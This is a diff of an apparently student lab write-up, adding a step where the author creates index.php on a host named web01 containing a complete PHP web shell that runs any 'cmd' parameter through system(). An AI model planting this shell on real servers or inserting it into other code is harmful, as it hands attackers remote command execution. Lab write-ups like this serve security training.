@@ -50,4 +50,25 @@ I took a screenshot of this for my second deliverable:
 
 ![image](https://github.com/user-attachments/assets/4ab520ac-0599-43aa-a9bc-1389a1a4104d)
 
+I then went back to web01, and created an index.php file with the following content:
+
+
+```
+<html>
+<body>
+<form method="GET" name="<?php echo basename($_SERVER['PHP_SELF']); ?>">
+<input type="TEXT" name="cmd" autofocus id="cmd" size="80">
+<input type="SUBMIT" value="Execute">
+</form>
+<pre>
+<?php
+    if(isset($_GET['cmd']))
+    {
+        system($_GET['cmd'] . ' 2>&1');
+    }
+?>
+</pre>
+</body>
+</html>
+```
 
